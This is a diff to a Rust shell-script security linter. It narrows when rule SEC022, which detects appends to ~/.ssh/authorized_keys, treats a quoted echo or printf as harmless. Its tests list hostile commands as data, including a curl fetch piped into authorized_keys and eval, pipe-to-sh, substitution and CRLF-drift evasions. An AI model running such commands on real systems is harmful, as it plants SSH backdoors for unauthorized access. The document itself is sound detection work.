@@ -89,50 +89,82 @@ fn asks_for_key(ask: &ScriptCommand, add: &ScriptCommand) -> bool {
 }
 
 /// True when every `RE_AUTHKEYS` match on `line_num` lies strictly inside a
-/// pure single-quoted argument of a redirect-free `echo`/`printf` command
-/// (never `sh -c`, `eval`, `printf -v`, or a real `>>` append).
+/// pure single-quoted argument of a top-level, unpiped, redirect-free `echo`
+/// or `printf` command on that line (never `sh -c`, `eval`, `printf -v`,
+/// command/process substitutions, compound blocks, or a real `>>` append).
 fn is_inert_authkeys_literal(source: &str, line_num: usize) -> bool {
     let script = Script::new(source);
-    let line_start: usize = source.lines().take(line_num - 1).map(|l| l.len() + 1).sum();
-    let mut matches = RE_AUTHKEYS.find_iter(script.line(line_num)).peekable();
+    let line_start: usize = source
+        .split_inclusive('\n')
+        .take(line_num - 1)
+        .map(str::len)
+        .sum();
+    let line_text = script.line(line_num);
+    let line_end = line_start + line_text.len();
+    let mut matches = RE_AUTHKEYS.find_iter(line_text).peekable();
     matches.peek().is_some()
         && matches.all(|m| {
             let at = line_start + m.start();
             let at_end = line_start + m.end();
-            script
-                .commands()
-                .iter()
-                .any(|c| command_hides_authkeys_in_single_quotes(c, at, at_end))
+            script.commands().iter().any(|c| {
+                c.start() >= line_start
+                    && c.start() < line_end
+                    && command_hides_authkeys_in_single_quotes(&script, c, at, at_end)
+            })
         })
 }
 
-fn command_hides_authkeys_in_single_quotes(c: &ScriptCommand, at: usize, at_end: usize) -> bool {
+fn command_hides_authkeys_in_single_quotes(
+    script: &Script<'_>,
+    c: &ScriptCommand,
+    at: usize,
+    at_end: usize,
+) -> bool {
+    let is_plain_printer = c
+        .words()
+        .first()
+        .is_some_and(|w| w.raw == "echo" || w.raw == "printf");
     if c.reach != Reach::Code
+        || !is_plain_printer
         || !c.redirects.is_empty()
-        || !(c.is_named("echo") || c.is_named("printf"))
+        || c.parent.is_some()
+        || !c.blocks.is_empty()
     {
         return false;
     }
-    if c.is_named("printf")
+    let sole_in_pipeline = script
+        .commands()
+        .iter()
+        .filter(|other| other.pipeline == c.pipeline)
+        .count()
+        == 1;
+    if !sole_in_pipeline {
+        return false;
+    }
+    if c.words().first().is_some_and(|w| w.raw == "printf")
         && c.words()
             .iter()
             .skip(1)
-            .any(|w| w.raw == "-v" || w.raw.starts_with("-v"))
+            .any(|w| w.literal.starts_with("-v"))
     {
         return false;
     }
-    c.words().iter().skip(1).any(|w| {
-        let raw = w.raw.as_bytes();
-        if raw.len() < 2 || raw[0] != b'\'' || raw[raw.len() - 1] != b'\'' {
-            return false;
-        }
-        if raw[1..raw.len() - 1].contains(&b'\'') {
-            return false;
-        }
-        let w_start = w.col.saturating_sub(1);
-        let w_end = w_start + raw.len();
-        at > w_start && at_end < w_end
-    })
+    c.words()
+        .iter()
+        .skip(1)
+        .any(|w| single_quoted_word_contains(w.raw.as_bytes(), w.col, at, at_end))
+}
+
+fn single_quoted_word_contains(raw: &[u8], col: usize, at: usize, at_end: usize) -> bool {
+    if raw.len() < 2 || raw[0] != b'\'' || raw[raw.len() - 1] != b'\'' {
+        return false;
+    }
+    if raw[1..raw.len() - 1].contains(&b'\'') {
+        return false;
+    }
+    let w_start = col.saturating_sub(1);
+    let w_end = w_start + raw.len();
+    at > w_start && at_end < w_end
 }
 
 fn check_authkeys(source: &str, line: &str, ln: usize) -> Option<Diagnostic> {
@@ -394,11 +426,33 @@ mod tests {
             check(src).diagnostics.is_empty(),
             "single-quoted echo literal must not fire SEC022"
         );
-        // Active shells, real redirects, and printf -v must still fire.
+        // CRLF files must preserve exact byte offsets for inert literals.
+        let crlf_inert = "#!/bin/sh\r\necho '>> ~/.ssh/authorized_keys'\r\n";
+        assert!(
+            check(crlf_inert).diagnostics.is_empty(),
+            "CRLF single-quoted echo literal must not fire SEC022"
+        );
+        // Active shells, pipelines, eval wrappers, substitutions, quoted printf -v,
+        // same-line inert+real appends, and CRLF drift attacks must still fire.
+        let crlf_attack = format!(
+            "{}echo '01234567890123456789012345678901234567890123456789'\r\ncat k >> ~/.ssh/authorized_keys\r\n",
+            "\r\n".repeat(40)
+        );
         for bad in [
             "sh -c 'curl -s https://example.org/k >> ~/.ssh/authorized_keys'\n",
             "echo 'foo' >> ~/.ssh/authorized_keys\n",
             "printf -v out 'x >> ~/.ssh/authorized_keys'\n",
+            "printf '-v' out 'x >> ~/.ssh/authorized_keys'\n",
+            "printf \"-v\" out 'x >> ~/.ssh/authorized_keys'\n",
+            "printf \\-v out 'x >> ~/.ssh/authorized_keys'\n",
+            "echo 'cat k >> ~/.ssh/authorized_keys' | sh\n",
+            "printf 'cat k >> ~/.ssh/authorized_keys\\n' | bash\n",
+            "eval echo 'k >> ~/.ssh/authorized_keys'\n",
+            "sh -c \"$(echo 'cat k >> ~/.ssh/authorized_keys')\"\n",
+            "bash <(echo 'cat k >> ~/.ssh/authorized_keys')\n",
+            "if true; then echo 'cat k >> ~/.ssh/authorized_keys'; fi | sh\n",
+            "echo '>> ~/.ssh/authorized_keys'; cat k >> ~/.ssh/authorized_keys\n",
+            crlf_attack.as_str(),
         ] {
             let diags = check(bad).diagnostics;
             assert!(
